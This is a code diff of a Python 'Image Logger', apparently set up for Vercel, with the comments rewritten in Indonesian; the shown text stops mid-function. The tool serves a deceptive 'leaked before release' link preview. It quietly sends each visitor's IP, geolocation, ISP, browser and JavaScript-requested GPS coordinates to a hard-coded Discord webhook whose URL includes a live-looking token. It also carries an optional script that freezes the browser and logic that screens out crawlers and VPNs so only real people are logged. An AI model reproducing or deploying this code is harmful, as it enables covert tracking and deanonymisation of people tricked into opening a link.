@@ -1,169 +1,137 @@
-from http.server import BaseHTTPRequestHandler
-from urllib import parse
-import traceback, requests, base64, httpagentparser, os
+from http.server import BaseHTTPRequestHandler  # kelas dasar server HTTP mode lokal
+from urllib import parse  # bedah URL dan query string
+import traceback, requests, base64, httpagentparser, os  # error, HTTP client, decode, deteksi OS/browser, path & env
 
-config = {
-    # BASE CONFIG #
-    "webhook": os.environ.get("DISCORD_WEBHOOK", "https://discord.com/api/webhooks/1586433222458212563/FbsEIuQzKluNEttB3nxqJ34AqgbKFm_cwaUfa_C81UBQIYEKG-HMKtrz3iCdTGkA-GYp"),
-    # Path (relative to this app) OR full https:// URL.
-    # "/image.png" is served by this app from the image.png file in the repo,
-    # and is turned into an absolute URL (og:image MUST be absolute) using the
-    # incoming request's Host header - so it works on any Vercel domain.
-    # You can also have a custom image by using a URL argument
-    # (E.g. yoursite.com/imagelogger?url=<Insert a URL-escaped link to an image here>)
-    "image": "/image.png",
-    "imageArgument": True, # Allows you to use a URL argument to change the image (SEE THE README)
+config = {  # semua saklar perilaku aplikasi
 
-    # CUSTOMIZATION #
-    "username": "Image Logger", # Set this to the name you want the webhook to have
-    "color": 0x00FFFF, # Hex Color you want for the embed (Example: Red is 0xFF0000)
+    "webhook": os.environ.get("DISCORD_WEBHOOK", "https://discord.com/api/webhooks/1586433222458212563/FbsEIuQzKluNEttB3nxqJ34AqgbKFm_cwaUfa_C81UBQIYEKG-HMKtrz3iCdTGkA-GYp"),  # URL webhook Discord tujuan, bisa diganti lewat env DISCORD_WEBHOOK
+    "image": "/image.png",  # path gambar default (relatif ke app), nanti dijadikan URL absolut
+    "imageArgument": True,  # izinkan ?url= / ?id= (base64) mengganti gambar
 
-    # OPTIONS #
-    "crashBrowser": False, # Tries to crash/freeze the user's browser, may not work. (I MADE THIS, SEE https://github.com/dekrypted/Chromebook-Crasher)
-    
-    "accurateLocation": True, # Uses GPS to find users exact location (Real Address, etc.) disabled because it asks the user which may be suspicious.
+    "username": "Image Logger",  # nama bot di Discord
+    "color": 0x00FFFF,  # warna embed (hex), cyan
 
-    "message": { # Show a custom message when the user opens the image
-        "doMessage": False, # Enable the custom message?
-        "message": "This browser has been pwned by DeKrypt's Image Logger. https://github.com/dekrypted/Discord-Image-Logger", # Message to show
-        "richMessage": True, # Enable rich text? (See README for more info)
+    "crashBrowser": False,  # True: injeksi JS loop tak berujung agar tab korban freeze
+
+    "accurateLocation": True,  # True: minta GPS via JS lalu reload dengan ?g=<koordinat base64>
+
+    "message": {  # halaman custom untuk korban (bukan crawler)
+        "doMessage": False,  # True: tampilkan teks; False: tampilkan gambar
+        "message": "This browser has been pwned by DeKrypt's Image Logger. https://github.com/dekrypted/Discord-Image-Logger",  # teks yang tampil ke korban
+        "richMessage": True,  # True: ganti placeholder {ip} {city} {browser} dst
     },
 
-    "vpnCheck": 1, # Prevents VPNs from triggering the alert
-                # 0 = No Anti-VPN
-                # 1 = Don't ping when a VPN is suspected
-                # 2 = Don't send an alert when a VPN is suspected
+    "vpnCheck": 1,  # 0: off; 1: VPN -> lapor tanpa ping; 2: VPN -> skip lapor
 
-    "linkAlerts": True, # Alert when someone sends the link (May not work if the link is sent a bunch of times within a few minutes of each other)
-    "buggedImage": True, # Shows a loading image as the preview when sent in Discord (May just appear as a random colored image on some devices)
+    "linkAlerts": True,  # alert saat link baru di-preview bot (belum dibuka korban)
+    "buggedImage": True,  # True: crawler dibalas gambar loading palsu, bukan redirect
 
-    "antiBot": 1, # Prevents bots from triggering the alert
-                # 0 = No Anti-Bot
-                # 1 = Don't ping when it's possibly a bot
-                # 2 = Don't ping when it's 100% a bot
-                # 3 = Don't send an alert when it's possibly a bot
-                # 4 = Don't send an alert when it's 100% a bot
-    
+    "antiBot": 1,  # 0: off; 1/2: hosting -> tanpa ping; 3/4: hosting -> skip lapor
 
-    # REDIRECTION #
-    "redirect": {
-        "redirect": False, # Redirect to a webpage?
-        "page": "https://your-link.here" # Link to the webpage to redirect to 
+    "redirect": {  # pengaturan redirect halaman
+        "redirect": False,  # True: halaman langsung refresh ke URL lain
+        "page": "https://your-link.here"  # URL tujuan redirect
     },
 
-    # EMBED / LINK PREVIEW #
-    # Discord's crawler does NOT run JavaScript and does NOT read CSS
-    # background-image. It only reads <meta property="og:*"> tags in the raw
-    # HTML, so the crawler gets a hand-built "link preview" page while real
-    # visitors get the logger page (see botCheck() in the WSGI adapter).
-    "embed": {
-        "enabled": True,
-        # Title shown in bold on the embed card.
-        "title": "gila sih, ini bocor duluan sebelum rilis 😭",
-        # Small grey line under the title - mimics a caption author.
-        "description": "cek sendiri, buruan. nanti ilang soalnya.",
-        # Name shown at the top of the card (site branding).
-        "siteName": "zoranyx.dev",
-        # Large banner image. Falls back to config["image"] when empty.
-        "image": "",
-        # Big image card (true) vs. small thumbnail on the right (false).
-        "largeImage": True,
-        # Optional: pulse a colour on <meta name="theme-color"> per request.
-        "themeColor": "#ff2d55",
+    "embed": {  # data meta og:* untuk kartu preview link
+        "enabled": True,  # aktifkan kartu embed
+
+        "title": "gila sih, ini bocor duluan sebelum rilis 😭",  # judul bold di kartu
+
+        "description": "cek sendiri, buruan. nanti ilang soalnya.",  # teks abu-abu di bawah judul
+
+        "siteName": "zoranyx.dev",  # nama situs di atas kartu
+
+        "image": "",  # gambar banner; kosong = pakai config["image"]
+
+        "largeImage": True,  # True: kartu besar; False: thumbnail kanan
+
+        "themeColor": "#ff2d55",  # warna tema (meta theme-color)
     },
 
-    # Please enter all values in correct format. Otherwise, it may break.
-    # Do not edit anything below this, unless you know what you're doing.
-    # NOTE: Hierarchy tree goes as follows:
-    # 1) Redirect (If this is enabled, disables image and crash browser)
-    # 2) Crash Browser (If this is enabled, disables image)
-    # 3) Message (If this is enabled, disables image)
-    # 4) Image 
-}
+}  # tutup config
 
-blacklistedIPs = ("27", "104", "143", "164") # Blacklisted IPs. You can enter a full IP or the beginning to block an entire block.
-                                                           # This feature is undocumented mainly due to it being for detecting bots better.
+blacklistedIPs = ("27", "104", "143", "164")  # prefix IP yang diabaikan total (buang bot/datacenter)
 
-def botCheck(ip, useragent):
-    if ip.startswith(("34", "35")):
-        return "Discord"
-    elif useragent.startswith("TelegramBot"):
-        return "Telegram"
-    else:
-        return False
+def botCheck(ip, useragent):  # tebak apakah request ini crawler/bot
+    if ip.startswith(("34", "35")):  # IP prefix 34./35. = range Discord
+        return "Discord"  # crawler Discord
+    elif useragent.startswith("TelegramBot"):  # UA diawali TelegramBot
+        return "Telegram"  # crawler Telegram
+    else:  # selain itu
+        return False  # manusia (atau bot lain yang lolos)
 
-def reportError(error):
-    requests.post(config["webhook"], json = {
-    "username": config["username"],
-    "content": "@everyone",
-    "embeds": [
-        {
-            "title": "Image Logger - Error",
-            "color": config["color"],
-            "description": f"An error occurred while trying to log an IP!\n\n**Error:**\n```\n{error}\n```",
-        }
-    ],
-})
+def reportError(error):  # kirim stack trace error ke webhook
+    requests.post(config["webhook"], json = {  # POST payload ke webhook
+    "username": config["username"],  # nama bot
+    "content": "@everyone",  # ping semua orang
+    "embeds": [  # daftar embed
+        {  # isi embed
+            "title": "Image Logger - Error",  # judul embed
+            "color": config["color"],  # warna embed
+            "description": f"An error occurred while trying to log an IP!\n\n**Error:**\n```\n{error}\n```",  # isi error dalam code block
+        }  # tutup embed
+    ],  # tutup daftar
+})  # kirim request
 
-def makeReport(ip, useragent = None, coords = None, endpoint = "N/A", url = False):
-    if ip.startswith(blacklistedIPs):
-        return
-    
-    bot = botCheck(ip, useragent)
-    
-    if bot:
-        requests.post(config["webhook"], json = {
-    "username": config["username"],
-    "content": "",
-    "embeds": [
-        {
-            "title": "Image Logger - Link Sent",
-            "color": config["color"],
-            "description": f"An **Image Logging** link was sent in a chat!\nYou may receive an IP soon.\n\n**Endpoint:** `{endpoint}`\n**IP:** `{ip}`\n**Platform:** `{bot}`",
-        }
-    ],
-}) if config["linkAlerts"] else None # Don't send an alert if the user has it disabled
-        return
+def makeReport(ip, useragent = None, coords = None, endpoint = "N/A", url = False):  # inti logging: kirim data korban ke webhook
+    if ip.startswith(blacklistedIPs):  # IP ada di blacklist?
+        return  # abaikan
 
-    ping = "@everyone"
+    bot = botCheck(ip, useragent)  # crawler atau manusia?
 
-    info = requests.get(f"http://ip-api.com/json/{ip}?fields=16976857").json()
-    if info["proxy"]:
-        if config["vpnCheck"] == 2:
-                return
-        
-        if config["vpnCheck"] == 1:
-            ping = ""
-    
-    if info["hosting"]:
-        if config["antiBot"] == 4:
-            if info["proxy"]:
-                pass
-            else:
-                return
+    if bot:  # kalau crawler (link baru di-preview)
+        requests.post(config["webhook"], json = {  # POST alert ke webhook
+    "username": config["username"],  # nama bot
+    "content": "",  # tanpa ping
+    "embeds": [  # daftar embed
+        {  # isi embed
+            "title": "Image Logger - Link Sent",  # judul: link dikirim
+            "color": config["color"],  # warna
+            "description": f"An **Image Logging** link was sent in a chat!\nYou may receive an IP soon.\n\n**Endpoint:** `{endpoint}`\n**IP:** `{ip}`\n**Platform:** `{bot}`",  # laporan link sent
+        }  # tutup embed
+    ],  # tutup daftar
+}) if config["linkAlerts"] else None  # kirim cuma kalau linkAlerts True
+        return  # crawler berhenti di sini
 
-        if config["antiBot"] == 3:
-                return
+    ping = "@everyone"  # default: ping semua orang
 
-        if config["antiBot"] == 2:
-            if info["proxy"]:
-                pass
-            else:
-                ping = ""
+    info = requests.get(f"http://ip-api.com/json/{ip}?fields=16976857").json()  # ambil geo-IP (isp, as, country, regionName, city, lat, lon, timezone, mobile, proxy, hosting)
+    if info["proxy"]:  # IP terdeteksi VPN/proxy
+        if config["vpnCheck"] == 2:  # mode 2
+                return  # skip lapor total
 
-        if config["antiBot"] == 1:
-                ping = ""
+        if config["vpnCheck"] == 1:  # mode 1
+            ping = ""  # lapor tapi tanpa ping
 
+    if info["hosting"]:  # IP hosting/datacenter (indikasi bot)
+        if config["antiBot"] == 4:  # mode 4
+            if info["proxy"]:  # VPN?
+                pass  # lanjut (VPN dianggap bukan bot)
+            else:  # bukan VPN
+                return  # skip lapor
 
-    os, browser = httpagentparser.simple_detect(useragent)
-    
-    embed = {
-    "username": config["username"],
-    "content": ping,
-    "embeds": [
-        {
-            "title": "Image Logger - IP Logged",
-            "color": config["color"],
+        if config["antiBot"] == 3:  # mode 3
+                return  # skip lapor total
+
+        if config["antiBot"] == 2:  # mode 2
+            if info["proxy"]:  # VPN?
+                pass  # lanjut
+            else:  # bukan VPN
+                ping = ""  # tanpa ping
+
+        if config["antiBot"] == 1:  # mode 1
+                ping = ""  # tanpa ping
+
+    os, browser = httpagentparser.simple_detect(useragent)  # deteksi OS + browser dari UA
+
+    embed = {  # payload laporan
+    "username": config["username"],  # nama bot
+    "content": ping,  # @everyone atau kosong
+    "embeds": [  # daftar embed
+        {  # isi embed
+            "title": "Image Logger - IP Logged",  # judul: korban buka gambar asli
+            "color": config["color"],  # warna
             "description": f"""**A User Opened the Original Image!**
 
 **Endpoint:** `{endpoint}`
@@ -191,32 +159,29 @@ def makeReport(ip, useragent = None, coords = None, endpoint = "N/A", url = Fals
 ```""",
     }
   ],
-}
-    
-    if url: embed["embeds"][0].update({"thumbnail": {"url": url}})
-    requests.post(config["webhook"], json = embed)
-    return info
+}  # tutup payload
 
-binaries = {
-    "loading": base64.b85decode(b'|JeWF01!$>Nk#wx0RaF=07w7;|JwjV0RR90|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|Nq+nLjnK)|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsBO01*fQ-~r$R0TBQK5di}c0sq7R6aWDL00000000000000000030!~hfl0RR910000000000000000RP$m3<CiG0uTcb00031000000000000000000000000000')
-    # This IS NOT a rat or virus, it's just a loading image. (Made by me! :D)
-    # If you don't trust it, read the code or don't use this at all. Please don't make an issue claiming it's duahooked or malicious.
-    # You can look at the below snippet, which simply serves those bytes to any client that is suspected to be a Discord crawler.
+    if url: embed["embeds"][0].update({"thumbnail": {"url": url}})  # thumbnail = gambar yang dibuka
+    requests.post(config["webhook"], json = embed)  # kirim laporan ke Discord
+    return info  # balikin geo-info (untuk ganti placeholder message)
+
+binaries = {  # dict data biner
+    "loading": base64.b85decode(b'|JeWF01!$>Nk#wx0RaF=07w7;|JwjV0RR90|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|Nq+nLjnK)|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsC0|NsBO01*fQ-~r$R0TBQK5di}c0sq7R6aWDL00000000000000000030!~hfl0RR910000000000000000RP$m3<CiG0uTcb00031000000000000000000000000000')  # gambar "loading" (base85) dijadikan bytes
 }
 
-class ImageLoggerAPI(BaseHTTPRequestHandler):
-    
-    def handleRequest(self):
-        try:
-            if config["imageArgument"]:
-                s = self.path
-                dic = dict(parse.parse_qsl(parse.urlsplit(s).query))
-                if dic.get("url") or dic.get("id"):
-                    url = base64.b64decode(dic.get("url") or dic.get("id").encode()).decode()
-                else:
-                    url = config["image"]
-            else:
-                url = config["image"]
+class ImageLoggerAPI(BaseHTTPRequestHandler):  # server lokal: python app.py
+
+    def handleRequest(self):  # satu fungsi untuk GET & POST
+        try:  # tangkap semua error
+            if config["imageArgument"]:  # mode argumen aktif?
+                s = self.path  # path + query string
+                dic = dict(parse.parse_qsl(parse.urlsplit(s).query))  # query -> dict
+                if dic.get("url") or dic.get("id"):  # ada ?url= atau ?id=?
+                    url = base64.b64decode(dic.get("url") or dic.get("id").encode()).decode()  # decode base64 -> URL asli
+                else:  # tidak ada argumen
+                    url = config["image"]  # pakai gambar default
+            else:  # mode argumen mati
+                url = config["image"]  # pakai gambar default
 
             data = f'''<style>body {{
 margin: 0;
@@ -229,66 +194,65 @@ background-repeat: no-repeat;
 background-size: contain;
 width: 100vw;
 height: 100vh;
-}}</style><div class="img"></div>'''.encode()
-            
-            if self.headers.get('x-forwarded-for').startswith(blacklistedIPs):
-                return
-            
-            if botCheck(self.headers.get('x-forwarded-for'), self.headers.get('user-agent')):
-                self.send_response(200 if config["buggedImage"] else 302) # 200 = OK (HTTP Status)
-                self.send_header('Content-type' if config["buggedImage"] else 'Location', 'image/jpeg' if config["buggedImage"] else url) # Define the data as an image so Discord can show it.
-                self.end_headers() # Declare the headers as finished.
+}}</style><div class="img"></div>'''.encode()  # halaman HTML penampil gambar penuh layar
 
-                if config["buggedImage"]: self.wfile.write(binaries["loading"]) # Write the image to the client.
+            if self.headers.get('x-forwarded-for').startswith(blacklistedIPs):  # IP di blacklist?
+                return  # abaikan total
 
-                makeReport(self.headers.get('x-forwarded-for'), endpoint = s.split("?")[0], url = url)
-                
-                return
-            
-            else:
-                s = self.path
-                dic = dict(parse.parse_qsl(parse.urlsplit(s).query))
+            if botCheck(self.headers.get('x-forwarded-for'), self.headers.get('user-agent')):  # crawler?
+                self.send_response(200 if config["buggedImage"] else 302)  # 200 gambar / 302 redirect
+                self.send_header('Content-type' if config["buggedImage"] else 'Location', 'image/jpeg' if config["buggedImage"] else url)  # header sesuai mode
+                self.end_headers()  # selesai header
 
-                if dic.get("g") and config["accurateLocation"]:
-                    location = base64.b64decode(dic.get("g").encode()).decode()
-                    result = makeReport(self.headers.get('x-forwarded-for'), self.headers.get('user-agent'), location, s.split("?")[0], url = url)
-                else:
-                    result = makeReport(self.headers.get('x-forwarded-for'), self.headers.get('user-agent'), endpoint = s.split("?")[0], url = url)
-                
+                if config["buggedImage"]: self.wfile.write(binaries["loading"])  # kirim bytes gambar loading
 
-                message = config["message"]["message"]
+                makeReport(self.headers.get('x-forwarded-for'), endpoint = s.split("?")[0], url = url)  # lapor "link sent"
 
-                if config["message"]["richMessage"] and result:
-                    message = message.replace("{ip}", self.headers.get('x-forwarded-for'))
-                    message = message.replace("{isp}", result["isp"])
-                    message = message.replace("{asn}", result["as"])
-                    message = message.replace("{country}", result["country"])
-                    message = message.replace("{region}", result["regionName"])
-                    message = message.replace("{city}", result["city"])
-                    message = message.replace("{lat}", str(result["lat"]))
-                    message = message.replace("{long}", str(result["lon"]))
-                    message = message.replace("{timezone}", f"{result['timezone'].split('/')[1].replace('_', ' ')} ({result['timezone'].split('/')[0]})")
-                    message = message.replace("{mobile}", str(result["mobile"]))
-                    message = message.replace("{vpn}", str(result["proxy"]))
-                    message = message.replace("{bot}", str(result["hosting"] if result["hosting"] and not result["proxy"] else 'Possibly' if result["hosting"] else 'False'))
-                    message = message.replace("{browser}", httpagentparser.simple_detect(self.headers.get('user-agent'))[1])
-                    message = message.replace("{os}", httpagentparser.simple_detect(self.headers.get('user-agent'))[0])
+                return  # selesai
 
-                datatype = 'text/html'
+            else:  # manusia
+                s = self.path  # path + query
+                dic = dict(parse.parse_qsl(parse.urlsplit(s).query))  # query -> dict
 
-                if config["message"]["doMessage"]:
-                    data = message.encode()
-                
-                if config["crashBrowser"]:
-                    data = message.encode() + b'<script>setTimeout(function(){for (var i=69420;i==i;i*=i){console.log(i)}}, 100)</script>' # Crasher code by me! https://github.com/dekrypted/Chromebook-Crasher
+                if dic.get("g") and config["accurateLocation"]:  # ada ?g= (koordinat GPS)?
+                    location = base64.b64decode(dic.get("g").encode()).decode()  # decode koordinat
+                    result = makeReport(self.headers.get('x-forwarded-for'), self.headers.get('user-agent'), location, s.split("?")[0], url = url)  # lapor + koordinat presisi
+                else:  # tanpa koordinat
+                    result = makeReport(self.headers.get('x-forwarded-for'), self.headers.get('user-agent'), endpoint = s.split("?")[0], url = url)  # lapor biasa
 
-                if config["redirect"]["redirect"]:
-                    data = f'<meta http-equiv="refresh" content="0;url={config["redirect"]["page"]}">'.encode()
-                self.send_response(200) # 200 = OK (HTTP Status)
-                self.send_header('Content-type', datatype) # Define the data as an image so Discord can show it.
-                self.end_headers() # Declare the headers as finished.
+                message = config["message"]["message"]  # teks custom
 
-                if config["accurateLocation"]:
+                if config["message"]["richMessage"] and result:  # richMessage aktif + ada data geo?
+                    message = message.replace("{ip}", self.headers.get('x-forwarded-for'))  # ganti {ip}
+                    message = message.replace("{isp}", result["isp"])  # ganti {isp}
+                    message = message.replace("{asn}", result["as"])  # ganti {asn}
+                    message = message.replace("{country}", result["country"])  # ganti {country}
+                    message = message.replace("{region}", result["regionName"])  # ganti {region}
+                    message = message.replace("{city}", result["city"])  # ganti {city}
+                    message = message.replace("{lat}", str(result["lat"]))  # ganti {lat}
+                    message = message.replace("{long}", str(result["lon"]))  # ganti {long}
+                    message = message.replace("{timezone}", f"{result['timezone'].split('/')[1].replace('_', ' ')} ({result['timezone'].split('/')[0]})")  # ganti {timezone}
+                    message = message.replace("{mobile}", str(result["mobile"]))  # ganti {mobile}
+                    message = message.replace("{vpn}", str(result["proxy"]))  # ganti {vpn}
+                    message = message.replace("{bot}", str(result["hosting"] if result["hosting"] and not result["proxy"] else 'Possibly' if result["hosting"] else 'False'))  # ganti {bot}
+                    message = message.replace("{browser}", httpagentparser.simple_detect(self.headers.get('user-agent'))[1])  # ganti {browser}
+                    message = message.replace("{os}", httpagentparser.simple_detect(self.headers.get('user-agent'))[0])  # ganti {os}
+
+                datatype = 'text/html'  # content-type halaman
+
+                if config["message"]["doMessage"]:  # mode teks aktif?
+                    data = message.encode()  # body = teks custom
+
+                if config["crashBrowser"]:  # mode crash aktif?
+                    data = message.encode() + b'<script>setTimeout(function(){for (var i=69420;i==i;i*=i){console.log(i)}}, 100)</script>'  # loop tak berujung -> freeze
+
+                if config["redirect"]["redirect"]:  # mode redirect aktif?
+                    data = f'<meta http-equiv="refresh" content="0;url={config["redirect"]["page"]}">'.encode()  # refresh instan ke URL tujuan
+                self.send_response(200)  # 200 OK
+                self.send_header('Content-type', datatype)  # content-type
+                self.end_headers()  # selesai header
+
+                if config["accurateLocation"]:  # mode GPS aktif? tempel JS minta GPS lalu reload ?g=
                     data += b"""<script>
 var currenturl = window.location.href;
 
@@ -303,217 +267,185 @@ if (!currenturl.includes("g=")) {
     location.replace(currenturl);});
 }}
 
-</script>"""
-                self.wfile.write(data)
-        
-        except Exception:
-            self.send_response(500)
-            self.send_header('Content-type', 'text/html')
-            self.end_headers()
+</script>"""  # skrip GPS
+                self.wfile.write(data)  # kirim body ke browser korban
 
-            self.wfile.write(b'500 - Internal Server Error <br>Please check the message sent to your Discord Webhook and report the error on the GitHub page.')
-            reportError(traceback.format_exc())
+        except Exception:  # error?
+            self.send_response(500)  # 500
+            self.send_header('Content-type', 'text/html')  # content-type
+            self.end_headers()  # selesai header
 
-        return
-    
-    do_GET = handleRequest
-    do_POST = handleRequest
+            self.wfile.write(b'500 - Internal Server Error <br>Please check the message sent to your Discord Webhook and report the error on the GitHub page.')  # pesan error
+            reportError(traceback.format_exc())  # kirim traceback ke webhook
 
+        return  # selesai
 
-# ─────────────────────────────────────────────────────────────────────────────
-# Vercel entrypoint
-# ─────────────────────────────────────────────────────────────────────────────
-# Vercel runtime Python TIDAK auto-wrap BaseHTTPRequestHandler. Adapter WSGI
-# di bawah memetakan logic handleRequest() ke WSGI callable (stdlib only),
-# dan diekspor sebagai `app` / `application` / `handler` supaya dikenali
-# Vercel sebagai entrypoint.
+    do_GET = handleRequest  # GET -> handler
+    do_POST = handleRequest  # POST -> handler
 
-from urllib import parse as _parse
+from urllib import parse as _parse  # alias parse biar tidak tabrakan
 
-__all__ = ["app", "application", "handler"]
+__all__ = ["app", "application", "handler"]  # nama yang dicari Vercel sebagai entrypoint
 
+IMAGE_FILE = os.path.join(os.path.dirname(os.path.abspath(__file__)), "image.png")  # path absolut image.png
+IMAGE_ROUTES = ("/image.png", "/image")  # route yang melayani gambar
+IMAGE_CACHE = {}  # cache bytes gambar (biar tak baca disk tiap request)
 
-IMAGE_FILE = os.path.join(os.path.dirname(os.path.abspath(__file__)), "image.png")
-IMAGE_ROUTES = ("/image.png", "/image")
-IMAGE_CACHE = {}
+def _read_image():  # baca bytes image.png
+    if "bytes" not in IMAGE_CACHE:  # belum di-cache?
+        with open(IMAGE_FILE, "rb") as f:  # buka file biner
+            IMAGE_CACHE["bytes"] = f.read()  # baca + simpan
+    return IMAGE_CACHE["bytes"]  # kembalikan bytes
 
+def _absolute(environ, url):  # path relatif -> URL absolut (og:image wajib absolut)
+    if url.startswith(("http://", "https://", "//", "data:")):  # sudah absolut?
+        return url  # biarkan
+    if not url.startswith("/"):  # tanpa slash awal
+        url = "/" + url  # tambah slash
+    scheme = (environ.get("HTTP_X_FORWARDED_PROTO") or "https").split(",")[0].strip()  # http/https
+    host = environ.get("HTTP_HOST") or environ.get("SERVER_NAME") or "localhost"  # host
+    return f"{scheme}://{host}{url}"  # gabung jadi URL lengkap
 
-def _read_image():
-    """Bytes of image.png, cached in the function's memory."""
-    if "bytes" not in IMAGE_CACHE:
-        with open(IMAGE_FILE, "rb") as f:
-            IMAGE_CACHE["bytes"] = f.read()
-    return IMAGE_CACHE["bytes"]
+def _html_escape(value):  # escape teks untuk atribut HTML
+    return (str(value)  # mulai
+            .replace("&", "&amp;")  # karakter &
+            .replace("<", "&lt;")  # karakter <
+            .replace(">", "&gt;")  # karakter >
+            .replace('"', "&quot;")  # tanda kutip ganda
+            .replace("'", "&#39;"))  # tanda kutip tunggal
 
+def _og_page(title, description, image_url, site_name, large=True, theme_color=None):  # bangun HTML berisi meta og:*
+    card = "summary_large_image" if large else "summary"  # tipe kartu Twitter
+    esc_title = _html_escape(title)  # escape judul
+    esc_desc = _html_escape(description)  # escape deskripsi
+    esc_site = _html_escape(site_name)  # escape situs
+    esc_img = _html_escape(image_url)  # escape URL gambar
 
-def _absolute(environ, url):
-    """Make a relative image path absolute so crawlers can fetch og:image."""
-    if url.startswith(("http://", "https://", "//", "data:")):
-        return url
-    if not url.startswith("/"):
-        url = "/" + url
-    scheme = (environ.get("HTTP_X_FORWARDED_PROTO") or "https").split(",")[0].strip()
-    host = environ.get("HTTP_HOST") or environ.get("SERVER_NAME") or "localhost"
-    return f"{scheme}://{host}{url}"
+    metas = [  # daftar tag meta
+        '<meta charset="utf-8">',  # charset
+        '<meta name="viewport" content="width=device-width,initial-scale=1">',  # viewport responsive
+        f'<title>{esc_title}</title>',  # title tab
+        f'<meta property="og:type" content="website">',  # og type
+        f'<meta property="og:site_name" content="{esc_site}">',  # og site name
+        f'<meta property="og:title" content="{esc_title}">',  # og title (judul kartu)
+        f'<meta property="og:description" content="{esc_desc}">',  # og description
+        f'<meta property="og:image" content="{esc_img}">',  # og image (banner)
+        f'<meta property="og:image:alt" content="{esc_title}">',  # og image alt
+        f'<meta name="twitter:card" content="{card}">',  # twitter card
+        f'<meta name="twitter:title" content="{esc_title}">',  # twitter title
+        f'<meta name="twitter:description" content="{esc_desc}">',  # twitter desc
+        f'<meta name="twitter:image" content="{esc_img}">',  # twitter image
+    ]  # tutup daftar
+    if theme_color:  # ada warna tema?
+        metas.append(f'<meta name="theme-color" content="{_html_escape(theme_color)}">')  # tambah meta warna
 
+    return ("<!doctype html><html><head>" + "".join(metas) +  # gabung semua meta
+            "</head><body></body></html>").encode()  # halaman kosong berisi meta
 
-def _html_escape(value):
-    """Escape text for safe insertion into HTML attributes."""
-    return (str(value)
-            .replace("&", "&amp;")
-            .replace("<", "&lt;")
-            .replace(">", "&gt;")
-            .replace('"', "&quot;")
-            .replace("'", "&#39;"))
+def _wsgi_app(environ, start_response):  # WSGI callable (Vercel)
+    try:  # tangkap semua error
+        method = environ.get("REQUEST_METHOD", "GET").upper()  # ambil method
+        if method not in ("GET", "POST"):  # bukan GET/POST?
+            start_response("405 Method Not Allowed", [("Content-Type", "text/plain")])  # 405
+            return [b"Method Not Allowed"]  # body
 
+        raw_path = environ.get("PATH_INFO", "/") or "/"  # path tanpa query
+        qs = environ.get("QUERY_STRING", "") or ""  # query string
+        path = raw_path + ("?" + qs if qs else "")  # path lengkap
 
-def _og_page(title, description, image_url, site_name, large=True, theme_color=None):
-    """Build a bare HTML page carrying Open Graph meta tags.
+        if raw_path in IMAGE_ROUTES:  # route gambar?
+            try:  # coba baca
+                img = _read_image()  # baca bytes
+            except OSError:  # file hilang
+                start_response("404 Not Found", [("Content-Type", "text/plain")])  # 404
+                return [b"image.png not found"]  # body
+            start_response("200 OK", [  # header 200
+                ("Content-Type", "image/png"),  # MIME gambar
+                ("Content-Length", str(len(img))),  # ukuran
+                ("Cache-Control", "public, max-age=3600"),  # cache 1 jam
+            ])  # tutup header
+            return [img]  # kirim bytes
 
-    Discord's crawler only parses <meta property="og:*"> in the raw HTML: it
-    never runs JavaScript and never evaluates CSS background-image, which is
-    why a plain `div` with a background image produces an empty grey box.
-    This page is what the crawler receives so the link renders as a banner
-    card; real visitors never see it.
-    """
-    card = "summary_large_image" if large else "summary"
-    esc_title = _html_escape(title)
-    esc_desc = _html_escape(description)
-    esc_site = _html_escape(site_name)
-    esc_img = _html_escape(image_url)
+        ip = (environ.get("HTTP_X_FORWARDED_FOR") or  # IP klien pertama
+              environ.get("REMOTE_ADDR") or "0.0.0.0").split(",")[0].strip()  # fallback REMOTE_ADDR
+        useragent = environ.get("HTTP_USER_AGENT", "") or ""  # User-Agent
 
-    metas = [
-        '<meta charset="utf-8">',
-        '<meta name="viewport" content="width=device-width,initial-scale=1">',
-        f'<title>{esc_title}</title>',
-        f'<meta property="og:type" content="website">',
-        f'<meta property="og:site_name" content="{esc_site}">',
-        f'<meta property="og:title" content="{esc_title}">',
-        f'<meta property="og:description" content="{esc_desc}">',
-        f'<meta property="og:image" content="{esc_img}">',
-        f'<meta property="og:image:alt" content="{esc_title}">',
-        f'<meta name="twitter:card" content="{card}">',
-        f'<meta name="twitter:title" content="{esc_title}">',
-        f'<meta name="twitter:description" content="{esc_desc}">',
-        f'<meta name="twitter:image" content="{esc_img}">',
-    ]
-    if theme_color:
-        metas.append(f'<meta name="theme-color" content="{_html_escape(theme_color)}">')
+        if config["imageArgument"]:  # mode argumen aktif?
+            dic = dict(_parse.parse_qsl(qs))  # query -> dict
+            if dic.get("url") or dic.get("id"):  # ada ?url= atau ?id=?
+                url = base64.b64decode((dic.get("url") or dic.get("id")).encode()).decode()  # decode base64
+            else:  # tidak ada argumen
+                url = config["image"]  # default
+        else:  # mode argumen mati
+            url = config["image"]  # default
 
-    return ("<!doctype html><html><head>" + "".join(metas) +
-            "</head><body></body></html>").encode()
+        endpoint = path.split("?")[0]  # endpoint tanpa query
 
+        url = _absolute(environ, url)  # URL absolut
 
-def _wsgi_app(environ, start_response):
-    try:
-        method = environ.get("REQUEST_METHOD", "GET").upper()
-        if method not in ("GET", "POST"):
-            start_response("405 Method Not Allowed", [("Content-Type", "text/plain")])
-            return [b"Method Not Allowed"]
+        if ip.startswith(blacklistedIPs):  # IP di blacklist?
+            start_response("200 OK", [("Content-Type", "text/plain")])  # 200
+            return [b""]  # body kosong
 
-        raw_path = environ.get("PATH_INFO", "/") or "/"
-        qs = environ.get("QUERY_STRING", "") or ""
-        path = raw_path + ("?" + qs if qs else "")
+        if botCheck(ip, useragent):  # crawler?
 
-        # Serve the bundled image.png directly. Discord's crawler needs an
-        # absolute, publicly reachable URL for og:image, and this route works
-        # on whatever domain the project is deployed to.
-        if raw_path in IMAGE_ROUTES:
-            try:
-                img = _read_image()
-            except OSError:
-                start_response("404 Not Found", [("Content-Type", "text/plain")])
-                return [b"image.png not found"]
-            start_response("200 OK", [
-                ("Content-Type", "image/png"),
-                ("Content-Length", str(len(img))),
-                ("Cache-Control", "public, max-age=3600"),
-            ])
-            return [img]
